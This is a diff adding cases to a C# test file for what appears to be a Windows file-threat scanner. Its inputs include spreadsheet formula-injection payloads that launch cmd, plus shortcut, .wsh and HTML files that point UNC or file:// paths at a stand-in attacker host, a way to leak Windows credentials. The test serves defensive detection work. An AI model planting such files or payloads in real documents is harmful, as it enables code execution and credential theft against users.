@@ -26,6 +26,14 @@ public sealed class WindowsFileTests
     [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Environment]\n\"UserInitMprLogonScript\"=\"C:\\\\Users\\\\a.cmd\"\n", "Windows Registry File", "NL-YARA-025")]
     [InlineData("a.csv", "note,powershell\rAna,=IF(1=1;cmd|'/c calc'!A0)\r", "Table in a Text File (CSV)", "NL-YARA-020")]
     [InlineData("a.csv", "ID;Product\r\n1;=cmd|'/c calc'!A0\r\n", "Excel Text Document (SYLK)", "NL-YARA-020")]
+    [InlineData("a.csv", "name,sum\r\nAna,\"=1+\r\ncmd|'/c calc'!A0\"\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
+    [InlineData("a.xls", "<table><tr><td>=cmd|'/c calc'!A0</td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-020")]
+    [InlineData("a.xls", "<html><table><tr><td>=cmd|'/c calc'!A0</td></tr></table></html>", "HTML / Script Document", "NL-YARA-020")]
+    [InlineData("a.csv", "{\\rtf1 },=cmd|'/c calc'!A0\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
+    [InlineData("a.wsh", "[ScriptFile]\r\nPath=\\\\files.sign-in.cfd\\a.js\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.url", "[InternetShortcut]\r\nURL=\\\\%USERNAME%.files.sign-in.cfd\\a\r\n", "Internet Shortcut", "NL-YARA-022")]
+    [InlineData("a.html", "<html><style>@import 'file://files.sign-in.cfd/a.css';</style></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.html", "<html><meta http-equiv='refresh' content='0;url=file://files.sign-in.cfd/a'></html>", "HTML / Script Document", "NL-YARA-022")]
     [InlineData("a.m3u", "#EXTM3U\n\\\\files.sign-in.cfd\\share\\a.mp3\n", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.url", "[InternetShortcut]\r\nURL=file:////files.sign-in.cfd/share/a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
     [InlineData("a.url", "From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\n[InternetShortcut]\r\nURL=\\\\files.sign-in.cfd\\a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
@@ -62,6 +70,11 @@ public sealed class WindowsFileTests
     [InlineData("a.reg", "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"a\"=-\r\n", ThreatVerdict.Benign)]
     [InlineData("a.csv", "name,sum\r\nAna,-12|3\r\nBen,=SUM(A1:A2)\r\n", ThreatVerdict.Benign)]
     [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Software\\Sessions]\n\"Protocol\"=\"ssh\"\n\"Text\"=\"Volume control\"\n", ThreatVerdict.Benign)]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nLocalizedResourceName=@%SystemRoot%\\system32\\shell32.dll,-21787\r\nIconResource=C:\\Program Files\\App\\app.exe,3\r\nIconFile=C:\\App\\app.exe\r\nIconIndex=0\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.library-ms", "<libraryDescription><iconReference>imageres.dll,-1002</iconReference></libraryDescription>", ThreatVerdict.Benign)]
+    [InlineData("a.reg", "REGEDIT4\n\n[HKEY_LOCAL_MACHINE\\SYSTEM\\Services\\cdrom]\n\"AutoRun\"=dword:00000000\n", ThreatVerdict.Benign)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:Agenda:\\\\n1.Budget.x\\\\n2.Garden\r\nEND:VCALENDAR\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.html", "<html><p>Our garden opens in March. Bring gloves, seeds and good shoes.</p><a href='file://files.example.org/a.docx'>Plan</a></html>", ThreatVerdict.Unknown)]
     [InlineData("a.csv", "- Soft | Warm | Order now!,+49 30 | 1234!\r\n", ThreatVerdict.Benign)]
     [InlineData("a.msc", "<MMC_ConsoleFile><String ID='1'>Access control</String></MMC_ConsoleFile>", ThreatVerdict.Benign)]
     [InlineData("a.theme", "[Control Panel\\Desktop]\r\nWallpaper=%SystemRoot%\\a.jpg\r\nSCRNSAVE.EXE=\r\n", ThreatVerdict.Benign)]
@@ -146,6 +159,15 @@ public sealed class WindowsFileTests
         Assert.Equal("Suspicious NL-MAIL-009", Verdict("a.eml", Mail("ben@fabrikam.com")));
         Assert.Equal("Unknown", Verdict("a.eml", Mail("ben@contoso.com")));
         Assert.Equal("Benign", Verdict("a.eml", Mail("ben@contoso.com"), "contoso.com"));
+
+        // Another recipient would make the server of an attacker one of them
+        Assert.Equal("Suspicious NL-MAIL-009", Verdict("a.eml", Mail("ben@fabrikam.com, x@contoso.com")));
+
+        // A link needs a click. Whether its server is unusual is only known with a list of the own ones.
+        const string page = "<html><p>Our garden opens in March. Bring gloves, seeds and good shoes.</p><a href='file://fs01.contoso.com/a.docx'>Plan</a></html>";
+        Assert.Equal("Unknown", Verdict("a.html", page));
+        Assert.Equal("Benign", Verdict("a.html", page, "contoso.com"));
+        Assert.Equal("Suspicious NL-YARA-022", Verdict("a.html", page, "fabrikam.com"));
     }
 
     /// <summary>Outlook opens such a link without the warning it shows for others (CVE-2024-21413).</summary>
